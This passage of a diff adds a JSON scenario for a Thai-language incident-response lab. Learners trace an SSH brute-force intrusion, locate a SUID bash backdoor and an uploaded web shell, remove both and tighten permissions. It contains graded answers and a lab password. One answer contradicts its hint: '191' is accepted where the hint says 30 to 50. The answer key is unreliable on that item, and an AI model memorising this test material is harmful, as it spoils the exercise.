+      "content": "<?php // order helper 17\nfunction f3149() { return 21; }\n"
+    },
+    {
+      "path": "/var/www/html/vendor/cart-19.js",
+      "owner": "www-data",
+      "group": "www-data",
+      "mode": "644",
+      "content": "<?php // order helper 446\nfunction f3084() { return 40; }\n"
+    },
+    {
+      "path": "/var/www/html/vendor/util-20.php",
+      "owner": "www-data",
+      "group": "www-data",
+      "mode": "644",
+      "content": "<?php // order helper 302\nfunction f5753() { return 8; }\n"
+    },
+    {
+      "path": "/var/www/html/vendor/mail-21.js",
+      "owner": "www-data",
+      "group": "www-data",
+      "mode": "644",
+      "content": "<?php // user helper 927\nfunction f6577() { return 62; }\n"
+    },
+    {
+      "path": "/var/www/html/assets/view-22.php",
+      "owner": "www-data",
+      "group": "www-data",
+      "mode": "644",
+      "content": "<?php // order helper 558\nfunction f3403() { return 13; }\n"
+    },
+    {
+      "path": "/var/www/html/vendor/view-23.php",
+      "owner": "www-data",
+      "group": "www-data",
+      "mode": "644",
+      "content": "<?php // order helper 239\nfunction f3999() { return 82; }\n"
+    },
+    {
+      "path": "/var/www/html/assets/cart-24.js",
+      "owner": "www-data",
+      "group": "www-data",
+      "mode": "644",
+      "content": "<?php // mail helper 867\nfunction f1508() { return 25; }\n"
+    },
+    {
+      "path": "/var/www/html/vendor/order-25.js",
+      "owner": "www-data",
+      "group": "www-data",
+      "mode": "644",
+      "content": "<?php // mail helper 45\nfunction f5283() { return 67; }\n"
+    },
+    {
+      "path": "/var/www/html/assets/util-26.php",
+      "owner": "www-data",
+      "group": "www-data",
+      "mode": "644",
+      "content": "<?php // cart helper 904\nfunction f3012() { return 13; }\n"
+    },
+    {
+      "path": "/var/www/html/lib/util-27.php",
+      "owner": "www-data",
+      "group": "www-data",
+      "mode": "644",
+      "content": "<?php // user helper 52\nfunction f6324() { return 66; }\n"
+    },
+    {
+      "path": "/var/www/html/vendor/order-28.js",
+      "owner": "www-data",
+      "group": "www-data",
+      "mode": "644",
+      "content": "<?php // user helper 940\nfunction f4433() { return 36; }\n"
+    },
+    {
+      "path": "/var/www/html/lib/cart-29.php",
+      "owner": "www-data",
+      "group": "www-data",
+      "mode": "644",
+      "content": "<?php // mail helper 522\nfunction f1511() { return 11; }\n"
+    },
+    {
+      "path": "/var/www/html/lib/util-30.css",
+      "owner": "www-data",
+      "group": "www-data",
+      "mode": "644",
+      "content": "<?php // mail helper 881\nfunction f7755() { return 97; }\n"
+    },
+    {
+      "path": "/var/www/html/vendor/view-31.css",
+      "owner": "www-data",
+      "group": "www-data",
+      "mode": "644",
+      "content": "<?php // order helper 792\nfunction f8193() { return 50; }\n"
+    },
+    {
+      "path": "/var/www/html/assets/cart-32.php",
+      "owner": "www-data",
+      "group": "www-data",
+      "mode": "644",
+      "content": "<?php // user helper 189\nfunction f1875() { return 33; }\n"
+    },
+    {
+      "path": "/var/www/html/vendor/view-33.css",
+      "owner": "www-data",
+      "group": "www-data",
+      "mode": "644",
+      "content": "<?php // user helper 740\nfunction f7677() { return 36; }\n"
+    },
+    {
+      "path": "/var/www/html/vendor/util-34.css",
+      "owner": "www-data",
+      "group": "www-data",
+      "mode": "644",
+      "content": "<?php // order helper 242\nfunction f7839() { return 97; }\n"
+    },
+    {
+      "path": "/var/www/html/assets/cart-35.css",
+      "owner": "www-data",
+      "group": "www-data",
+      "mode": "644",
+      "content": "<?php // order helper 1\nfunction f5546() { return 76; }\n"
+    },
+    {
+      "path": "/var/www/html/lib/util-36.js",
+      "owner": "www-data",
+      "group": "www-data",
+      "mode": "644",
+      "content": "<?php // order helper 480\nfunction f81() { return 72; }\n"
+    },
+    {
+      "path": "/var/www/html/vendor/mail-37.css",
+      "owner": "www-data",
+      "group": "www-data",
+      "mode": "644",
+      "content": "<?php // order helper 62\nfunction f7663() { return 56; }\n"
+    },
+    {
+      "path": "/var/www/html/lib/util-38.css",
+      "owner": "www-data",
+      "group": "www-data",
+      "mode": "644",
+      "content": "<?php // cart helper 350\nfunction f5664() { return 71; }\n"
+    },
+    {
+      "path": "/var/www/html/assets/mail-39.css",
+      "owner": "www-data",
+      "group": "www-data",
+      "mode": "644",
+      "content": "<?php // mail helper 599\nfunction f739() { return 42; }\n"
+    },
+    {
+      "path": "/var/www/html/assets/order-40.js",
+      "owner": "www-data",
+      "group": "www-data",
+      "mode": "644",
+      "content": "<?php // order helper 740\nfunction f5055() { return 50; }\n"
+    },
+    {
+      "path": "/var/www/html/vendor/mail-41.php",
+      "owner": "www-data",
+      "group": "www-data",
+      "mode": "644",
+      "content": "<?php // order helper 780\nfunction f1269() { return 15; }\n"
+    },
+    {
+      "path": "/var/www/html/assets/view-42.php",
+      "owner": "www-data",
+      "group": "www-data",
+      "mode": "644",
+      "content": "<?php // user helper 96\nfunction f4620() { return 89; }\n"
+    },
+    {
+      "path": "/var/www/html/vendor/mail-43.css",
+      "owner": "www-data",
+      "group": "www-data",
+      "mode": "644",
+      "content": "<?php // search helper 649\nfunction f2462() { return 99; }\n"
+    },
+    {
+      "path": "/var/www/html/lib/view-44.js",
+      "owner": "www-data",
+      "group": "www-data",
+      "mode": "644",
+      "content": "<?php // mail helper 266\nfunction f4358() { return 10; }\n"
+    },
+    {
+      "path": "/var/www/html/vendor/view-45.php",
+      "owner": "www-data",
+      "group": "www-data",
+      "mode": "644",
+      "content": "<?php // mail helper 891\nfunction f4407() { return 39; }\n"
+    },
+    {
+      "path": "/var/www/html/lib/order-46.css",
+      "owner": "www-data",
+      "group": "www-data",
+      "mode": "644",
+      "content": "<?php // cart helper 742\nfunction f8513() { return 15; }\n"
+    },
+    {
+      "path": "/var/www/html/lib/order-47.php",
+      "owner": "www-data",
+      "group": "www-data",
+      "mode": "644",
+      "content": "<?php // order helper 880\nfunction f1773() { return 20; }\n"
+    },
+    {
+      "path": "/var/www/html/assets/util-48.js",
+      "owner": "www-data",
+      "group": "www-data",
+      "mode": "644",
+      "content": "<?php // search helper 785\nfunction f2165() { return 24; }\n"
+    },
+    {
+      "path": "/var/www/html/lib/view-49.js",
+      "owner": "www-data",
+      "group": "www-data",
+      "mode": "644",
+      "content": "<?php // cart helper 999\nfunction f9598() { return 43; }\n"
+    },
+    {
+      "path": "/var/www/html/vendor/util-50.php",
+      "owner": "www-data",
+      "group": "www-data",
+      "mode": "644",
+      "content": "<?php // user helper 16\nfunction f7109() { return 92; }\n"
+    },
+    {
+      "path": "/var/www/html/vendor/cart-51.php",
+      "owner": "www-data",
+      "group": "www-data",
+      "mode": "644",
+      "content": "<?php // cart helper 430\nfunction f6627() { return 44; }\n"
+    },
+    {
+      "path": "/var/www/html/assets/util-52.css",
+      "owner": "www-data",
+      "group": "www-data",
+      "mode": "644",
+      "content": "<?php // cart helper 826\nfunction f8811() { return 71; }\n"
+    },
+    {
+      "path": "/var/www/html/lib/mail-53.php",
+      "owner": "www-data",
+      "group": "www-data",
+      "mode": "644",
+      "content": "<?php // user helper 851\nfunction f3211() { return 48; }\n"
+    },
+    {
+      "path": "/var/www/html/vendor/util-54.php",
+      "owner": "www-data",
+      "group": "www-data",
+      "mode": "644",
+      "content": "<?php // cart helper 472\nfunction f1796() { return 6; }\n"
+    },
+    {
+      "path": "/var/www/html/lib/cart-55.css",
+      "owner": "www-data",
+      "group": "www-data",
+      "mode": "644",
+      "content": "<?php // cart helper 198\nfunction f179() { return 69; }\n"
+    },
+    {
+      "path": "/var/www/html/vendor/mail-56.css",
+      "owner": "www-data",
+      "group": "www-data",
+      "mode": "644",
+      "content": "<?php // cart helper 404\nfunction f5219() { return 23; }\n"
+    },
+    {
+      "path": "/var/www/html/vendor/cart-57.php",
+      "owner": "www-data",
+      "group": "www-data",
+      "mode": "644",
+      "content": "<?php // user helper 204\nfunction f4692() { return 14; }\n"
+    },
+    {
+      "path": "/var/www/html/assets/view-58.js",
+      "owner": "www-data",
+      "group": "www-data",
+      "mode": "644",
+      "content": "<?php // cart helper 774\nfunction f4352() { return 56; }\n"
+    },
+    {
+      "path": "/var/www/html/assets/order-59.js",
+      "owner": "www-data",
+      "group": "www-data",
+      "mode": "644",
+      "content": "<?php // order helper 840\nfunction f7982() { return 38; }\n"
+    },
+    {
+      "path": "/var/www/html/lib/retrieval.php",
+      "owner": "www-data",
+      "group": "www-data",
+      "mode": "644",
+      "content": "<?php\n// document retrieval helper (no dynamic code execution here)\nfunction retrieval($id) { return $id; }\n"
+    },
+    {
+      "path": "/var/www/html/assets/app.js",
+      "owner": "www-data",
+      "group": "www-data",
+      "mode": "644",
+      "content": "// evaluate cart total\nfunction evaluateCart(c) { return c.length; }\n"
+    }
+  ],
+  "goals": [
+    {
+      "id": "g0",
+      "text": "login เข้าเซิร์ฟเวอร์ (รหัสผ่าน Admin#2026)",
+      "check": {
+        "type": "loggedIn"
+      },
+      "hints": [
+        "พิมพ์ชื่อบัญชีของคุณที่ login:",
+        "จากนั้นรหัสผ่าน Admin#2026",
+        "ชื่อ = ชื่อที่คุณ login เว็บแอป"
+      ],
+      "why": "เหมือนใส่รหัสเปิดเครื่องจริง ต้องเข้าสู่ระบบก่อนถึงจะสั่งงานได้ คลิกในกรอบดำด้านขวา พิมพ์ชื่อบัญชีของคุณ Enter แล้วพิมพ์รหัสผ่าน Enter"
+    },
+    {
+      "id": "g1",
+      "text": "หาไฟล์ที่มี SUID ทั้งระบบ (find ... -perm -4000)",
+      "check": {
+        "type": "ran",
+        "re": "^(sudo\\s+)?find\\s+/.*-perm\\s+[-/]?4000"
+      },
+      "hints": [
+        "find / แล้วตามด้วยเงื่อนไข",
+        "-perm -4000 คือบิต setuid ถูกเปิด และอย่าลืม -type f",
+        "find / -perm -4000 -type f 2>/dev/null"
+      ],
+      "why": "ไฟล์ SUID คือไฟล์ที่ใครรันก็ได้สิทธิ์ของเจ้าของไฟล์ (มักเป็น root = สิทธิ์สูงสุด) ผู้บุกชอบแอบสร้างไว้เป็นประตูหลัง จึงต้องลิสต์ทั้งหมดก่อน แล้วค่อยดูว่าอันไหนแปลก",
+      "parts": [
+        [
+          "find /",
+          "ค้นหาไฟล์ เริ่มจากรากของระบบ (ทั้งเครื่อง)"
+        ],
+        [
+          "-perm -4000",
+          "เอาเฉพาะไฟล์ที่เปิดบิต SUID"
+        ],
+        [
+          "-type f",
+          "เอาเฉพาะไฟล์ ไม่เอาโฟลเดอร์"
+        ],
+        [
+          "2>/dev/null",
+          "ซ่อนข้อความ error \"Permission denied\" ที่รกหน้าจอ"
+        ]
+      ]
+    },
+    {
+      "id": "q1",
+      "text": "คำถาม: ในรายการ SUID มี 1 ไฟล์ที่ผิดที่ผิดทาง path เต็มคืออะไร",
+      "check": {
+        "type": "answer",
+        "accept": [
+          "/tmp/.hidden/bash"
+        ]
+      },
+      "hints": [
+        "ไฟล์ SUID ปกติอยู่ใน /usr/bin",
+        "โปรแกรมระบบไม่ควรอยู่ใน /tmp และโฟลเดอร์ซ่อน",
+        "อยู่ใต้ /tmp ในโฟลเดอร์ที่ขึ้นต้นด้วยจุด"
+      ],
+      "why": "ดูรายการที่ได้จากข้อก่อน โปรแกรมปกติอยู่ในโฟลเดอร์ระบบ เช่น /usr/bin หรือ /bin ให้หา 1 บรรทัดที่อยู่ผิดที่ แล้วพิมพ์ path เต็มของมัน (ขึ้นต้นด้วย /)"
+    },
+    {
+      "id": "g2",
+      "text": "นับ login ที่ล้มเหลวใน /var/log/auth.log ด้วย grep",
+      "check": {
+        "type": "ran",
+        "re": "grep.*Failed"
+      },
+      "hints": [
+        "grep ค้นข้อความ ใช้ -c นับบรรทัดที่ตรง",
+        "ค้นคำว่า Failed password",
+        "grep -c 'Failed password' /var/log/auth.log"
+      ],
+      "why": "ก่อนไล่หาตัวการ ต้องรู้ก่อนว่าเหตุเกิดมากแค่ไหน ไฟล์ auth.log จดทุกครั้งที่มีคนล็อกอิน ทั้งผ่านและไม่ผ่าน",
+      "parts": [
+        [
+          "grep",
+          "ค้นบรรทัดที่มีข้อความที่ต้องการ"
+        ],
+        [
+          "-c",
+          "ไม่ต้องแสดงบรรทัด ให้นับจำนวนบรรทัดที่ตรง"
+        ],
+        [
+          "'Failed password'",
+          "ข้อความที่ค้น = ล็อกอินผิดรหัส"
+        ],
+        [
+          "/var/log/auth.log",
+          "ไฟล์ที่ค้น"
+        ]
+      ]
+    },
+    {
+      "id": "q2",
+      "text": "คำถาม: มี 'Failed password' ทั้งหมดกี่บรรทัด",
+      "check": {
+        "type": "answer",
+        "accept": [
+          "191"
+        ]
+      },
+      "hints": [
+        "ใช้ผลจาก grep -c",
+        "ถ้าไฟล์อ่านไม่ได้ ตรวจว่าคุณอยู่กลุ่ม adm (id)",
+        "ตัวเลขสองหลัก ระหว่าง 30–50"
+      ],
+      "why": "ตอบเป็นตัวเลขจากผลของคำสั่งในข้อก่อน"
+    },
+    {
+      "id": "g3",
+      "text": "นับว่าแต่ละ IP ล็อกอินผิดกี่ครั้ง แล้วเรียงจากมากไปน้อย (ต่อหลายคำสั่งด้วย |)",
+      "check": {
+        "type": "ran",
+        "re": "uniq\\s+-c"
+      },
+      "hints": [
+        "IP อยู่ฟิลด์ที่ 9 เมื่อแบ่งด้วยช่องว่าง",
+        "grep ... | cut -d' ' -f9 | sort | uniq -c",
+        "ปิดท้ายด้วย | sort -rn เพื่อเรียงมากไปน้อย"
+      ],
+      "why": "มีล็อกอินผิดเป็นร้อย ต้องนับว่า \"แต่ละ IP ผิดกี่ครั้ง\" เหมือนนับคะแนน ใช้หลายคำสั่งต่อกันด้วยเครื่องหมาย | (ไปป์ = ส่งผลของคำสั่งซ้ายให้คำสั่งขวาทำต่อ)",
+      "parts": [
+        [
+          "grep Failed /var/log/auth.log",
+          "ดึงเฉพาะบรรทัดที่ล็อกอินผิด"
+        ],
+        [
+          "awk '{print $(NF-3)}'",
+          "ตัดเอาเฉพาะ \"คำที่อยู่ถอยหลังจากท้ายบรรทัด 3 คำ\" ซึ่งก็คือ IP (ท้ายบรรทัดเป็น IP port เลข ssh2)"
+        ],
+        [
+          "sort",
+          "เรียงให้ IP เหมือนกันอยู่ติดกัน"
+        ],
+        [
+          "uniq -c",
+          "นับว่าแต่ละ IP ซ้ำกี่ครั้ง"
+        ],
+        [
+          "sort -rn",
+          "เรียงจากมากไปน้อย"
+        ],
+        [
+          "head",
+          "แสดงแค่ 10 บรรทัดบนสุด"
+        ]
+      ]
+    },
+    {
+      "id": "q3",
+      "text": "IP ไหนล็อกอินผิดมากที่สุด? (ตอบเป็นเลข IP)",
+      "check": {
+        "type": "answer",
+        "accept": [
+          "198.51.100.77"
+        ]
+      },
+      "hints": [
+        "grep Failed /var/log/auth.log | awk '{print $(NF-3)}' | sort | uniq -c | sort -rn | head",
+        "IP อยู่ก่อนคำว่า port ในแต่ละบรรทัด",
+        "เลขหน้า = จำนวนครั้ง อันดับแรกคือคำตอบ"
+      ],
+      "why": "ดูผลของข้อก่อน เลขหน้า IP คือจำนวนครั้ง บรรทัดบนสุดคือมากที่สุด"
+    },
+    {
+      "id": "q7",
+      "text": "IP ที่ผิดมากที่สุดนั้น เคยล็อกอินสำเร็จไหม? (ตอบ เคย หรือ ไม่เคย)",
+      "check": {
+        "type": "answer",
+        "accept": [
+          "ไม่เคย"
+        ]
+      },
+      "hints": [
+        "grep Accepted /var/log/auth.log | grep IPที่ได้จากข้อก่อน",
+        "ถ้าไม่มีผลลัพธ์ = ไม่เคย",
+        "สแกนเนอร์ที่ไม่เคยเข้าได้ ไม่ใช่ผู้บุกที่น่ากังวลที่สุด"
+      ],
+      "why": "ล็อกอินสำเร็จจะมีบรรทัดคำว่า Accepted ลองค้นคำว่า Accepted แล้วดูว่ามี IP นั้นอยู่ไหม ถ้าไม่มีเลย = ไม่เคย (แค่สแกนเนอร์ที่พยายามเดาแต่เข้าไม่ได้)",
+      "parts": [
+        [
+          "grep Accepted /var/log/auth.log",
+          "ค้นบรรทัดที่ล็อกอินสำเร็จ"
+        ],
+        [
+          "| grep <IP>",
+          "แล้วกรองต่อเฉพาะบรรทัดที่มี IP ที่ต้องการ (แทน <IP> ด้วยเลข IP จริง)"
+        ]
+      ]
+    },
+    {
+      "id": "q6",
+      "text": "ในบรรทัดที่ล็อกอินสำเร็จ (Accepted) มี IP จากภายนอก 1 ตัว คือ IP อะไร? (IP ภายในองค์กรขึ้นต้นด้วย 192.168 ไม่นับ)",
+      "check": {
+        "type": "answer",
+        "accept": [
+          "203.0.113.45"
+        ]
+      },
+      "hints": [
+        "grep Accepted /var/log/auth.log | grep -v 192.168",
+        "IP ภายนอกที่ปรากฏในบรรทัด Accepted",
+        "ลองตามต่อด้วย grep IPนั้น /var/log/auth.log | head"
+      ],
+      "why": "ตัวผู้บุกจริงไม่จำเป็นต้องเป็นตัวที่ล้มเหลวมากสุด แต่คือคนที่ \"เข้าได้จริง\" จากข้างนอก",
+      "parts": [
+        [
+          "grep Accepted /var/log/auth.log",
+          "ค้นบรรทัดที่ล็อกอินสำเร็จ"
+        ],
+        [
+          "| grep -v 192.168",
+          "-v = ตัดบรรทัดที่มี 192.168 ทิ้ง เหลือแต่ IP ภายนอก"
+        ]
+      ]
+    },
+    {
+      "id": "q4",
+      "text": "IP ภายนอกนั้นล็อกอินสำเร็จด้วยชื่อบัญชีอะไร? (ตอบชื่อบัญชี)",
+      "check": {
+        "type": "answer",
+        "accept": [
+          "nong"
+        ]
+      },
+      "hints": [
+        "grep Accepted /var/log/auth.log | grep -v 192.168",
+        "IP ที่ไม่ขึ้นต้นด้วย 192.168 คือ IP ภายนอก",
+        "ชื่อบัญชีอยู่หลังคำว่า for"
+      ],
+      "why": "ในบรรทัด Accepted จะเขียนว่า Accepted password for <ชื่อบัญชี> from <IP> ชื่ออยู่หลังคำว่า for"
+    },
+    {
+      "id": "g4",
+      "text": "ค้นหา web shell: grep -r หา eval ใน /var/www/html",
+      "check": {
+        "type": "ran",
+        "re": "grep\\s+(-\\w+\\s+)*-?\\w*r\\w*\\s+.*eval"
+      },
+      "hints": [
+        "grep -r ค้นแบบเจาะลงโฟลเดอร์ย่อย ค้นคำว่า eval",
+        "บางไฟล์คุณอ่านไม่ได้จึงมี Permission denied ปิดเสียงรบกวนด้วย 2>/dev/null",
+        "grep -r eval /var/www/html 2>/dev/null"
+      ],
+      "why": "web shell คือไฟล์สคริปต์ที่ผู้บุกแอบวางบนเว็บ เพื่อสั่งงานเครื่องจากระยะไกล มักมีคำว่า eval ในโค้ด จึงค้นหาคำนี้ในโฟลเดอร์เว็บ",
+      "parts": [
+        [
+          "grep -r eval",
+          "ค้นคำว่า eval ทุกไฟล์ใต้โฟลเดอร์ (-r = เจาะลงโฟลเดอร์ย่อย)"
+        ],
+        [
+          "/var/www/html",
+          "โฟลเดอร์ของเว็บไซต์"
+        ],
+        [
+          "2>/dev/null",
+          "ซ่อนข้อความ Permission denied"
+        ]
+      ]
+    },
+    {
+      "id": "q5",
+      "text": "path เต็มของ web shell คืออะไร? (ระวัง: ไฟล์ปกติบางตัวก็มีคำว่า eval เช่นอยู่ในชื่อ retrieval.php ต้องดูว่าไฟล์ไหนใช้ eval สั่งงานจากข้อมูลที่ส่งเข้ามา)",
+      "check": {
+        "type": "answer",
+        "accept": [
+          "/var/www/html/uploads/.img.php"
+        ]
+      },
+      "hints": [
+        "ดูผลจาก grep -r",
+        "อยู่ในโฟลเดอร์ที่เว็บให้ผู้ใช้อัปโหลด",
+        "/var/www/html/uploads/.img..."
+      ],
+      "why": "ดูผลของข้อก่อน เลือกไฟล์ที่เนื้อหาน่าสงสัย (ใช้ cat <ไฟล์> เปิดอ่านได้) และอยู่ในโฟลเดอร์ที่ผู้ใช้อัปโหลดไฟล์ได้"
+    },
+    {
+      "id": "g5",
+      "text": "ลบ web shell ออก",
+      "check": {
+        "type": "missing",
+        "path": "/var/www/html/uploads/.img.php"
+      },
+      "hints": [
+        "rm ลบไฟล์ (ใช้ path เต็ม)",
+        "ลองลบดูเลย: โฟลเดอร์ uploads เป็น 777 ใครก็ลบไฟล์ข้างในได้ ทั้งที่ไม่ใช่เจ้าของ นี่คือปัญหาของสิทธิ์ที่หลวม",
+        "rm /var/www/html/uploads/.img.php"
+      ],
+      "why": "พบแล้วต้องกำจัด ใช้ rm (remove) ลบไฟล์ ต้องพิมพ์ path เต็ม",
+      "parts": [
+        [
+          "rm",
+          "ลบไฟล์"
+        ],
+        [
+          "/var/www/html/uploads/.img.php",
+          "path เต็มของไฟล์ที่จะลบ (ไฟล์ขึ้นต้นด้วยจุด = ไฟล์ซ่อน)"
+        ]
+      ]
+    },
+    {
+      "id": "g6",
+      "text": "ปิด backdoor SUID bash (ลบไฟล์ หรืออย่างน้อยถอดบิต SUID)",
+      "check": {
+        "type": "mode",
+        "path": "/tmp/.hidden/bash",
+        "noBits": "4000",
+        "orMissing": true
+      },
+      "hints": [
+        "ควรลบทิ้ง แต่ถอดบิตก็นับ",
+        "sudo rm หรือ sudo chmod u-s",
+        "sudo rm /tmp/.hidden/bash"
+      ],
+      "why": "ผู้บุกแอบสร้างสำเนา bash ที่เป็น SUID ไว้ ใครรันก็ได้สิทธิ์ root ต้องปิด ใช้ sudo (รันด้วยสิทธิ์ผู้ดูแล) เพราะไฟล์นี้ไม่ใช่ของคุณ",
+      "parts": [
+        [
+          "sudo",
+          "รันคำสั่งด้วยสิทธิ์ผู้ดูแล"
+        ],
+        [
+          "rm",
+          "ลบไฟล์"
+        ],
+        [
+          "/tmp/.hidden/bash",
+          "ไฟล์ SUID ที่ผิดที่ (ที่คุณหาเจอในข้อ 3)"
+        ]
+      ]
+    },
+    {
+      "id": "g7",
+      "text": "แก้โฟลเดอร์ uploads ไม่ให้ใครก็เขียนได้ (ตั้งเป็น 755)",
+      "check": {
+        "type": "mode",
+        "path": "/var/www/html/uploads",
+        "noBits": "002"
+      },
+      "hints": [
+        "สิทธิ์ปัจจุบันคือ 777",
+        "คุณไม่ใช่เจ้าของโฟลเดอร์ (www-data) จึงต้องใช้ sudo",
+        "sudo chmod 755 /var/www/html/uploads"
+      ],
+      "why": "สิทธิ์ 777 แปลว่าใครก็เขียน/ลบไฟล์ในโฟลเดอร์ได้ ผู้บุกจึงอัปโหลด web shell ได้ ต้องลดเป็น 755 (เจ้าของแก้ได้ คนอื่นอ่านอย่างเดียว)",
+      "parts": [
+        [
+          "sudo",
+          "รันด้วยสิทธิ์ผู้ดูแล"
+        ],
+        [
+          "chmod 755",
+          "เปลี่ยนสิทธิ์เป็น 755 = เจ้าของ อ่าน/เขียน/รัน, คนอื่น อ่าน/รัน"
+        ],
+        [
+          "/var/www/html/uploads",
+          "โฟลเดอร์ที่จะแก้"
+        ]
+      ]
+    }
+  ],
+  "debrief": "สรุปเหตุการณ์: ผู้โจมตีจาก 203.0.113.45 ไล่เดารหัสผ่าน SSH ราว 30 ครั้งและเข้าได้ที่บัญชี nong (รหัสผ่านอ่อน) แล้วใช้ sudo คัดลอก bash ไปไว้ที่ /tmp/.hidden พร้อมเปิดบิต SUID เพื่อกลับมาเป็น root ได้ทุกเมื่อ และมี web shell ใน uploads (777) ที่รันคำสั่งผ่านเว็บ สิ่งที่ต้องรายงานในงานจริง: ไทม์ไลน์ (03:02 เริ่ม brute force, 03:41 เข้าได้, 03:44 สร้าง backdoor), บัญชีที่ถูกยึด (nong ต้องรีเซ็ตรหัสผ่านและตรวจ sudoers), ช่องทางที่ปิดแล้ว, สิ่งที่ยังต้องทำ (บล็อก IP, เปิด key-only SSH และ fail2ban, ตรวจหา persistence อื่น, สืบว่า nong ใช้รหัสผ่านซ้ำที่อื่นหรือไม่)",
+  "cheat": [
+    [
+      "ls, cd, cat <ไฟล์>",
+      "ดูรายการไฟล์, เข้าโฟลเดอร์, เปิดอ่านไฟล์"
+    ],
+    [
+      "grep <คำ> <ไฟล์>",
+      "ค้นบรรทัดที่มีคำนั้น (-c นับ, -v ตัดทิ้ง, -r ค้นทั้งโฟลเดอร์)"
+    ],
+    [
+      "|  (ไปป์)",
+      "ส่งผลของคำสั่งซ้ายให้คำสั่งขวาทำต่อ ต่อกันได้หลายชั้น"
+    ],
+    [
+      "sort, uniq -c",
+      "เรียงข้อความ / นับบรรทัดที่ซ้ำกัน (ต้อง sort ก่อน uniq)"
+    ],
+    [
+      "find / -perm -4000",
+      "ค้นไฟล์ตามสิทธิ์ (ที่นี่ = ไฟล์ SUID)"
+    ],
+    [
+      "sudo <คำสั่ง>",
+      "รันด้วยสิทธิ์ผู้ดูแลระบบ (root)"
+    ],
+    [
+      "chmod 755 <ที่อยู่>",
+      "เปลี่ยนสิทธิ์ไฟล์/โฟลเดอร์"
+    ],
+    [
+      "2>/dev/null",
+      "ซ่อนข้อความ error ท้ายคำสั่ง"
+    ],
+    [
+      "help",
+      "ดูคำสั่งที่เทอร์มินัลนี้ใช้ได้"
+    ]
+  ]
+}
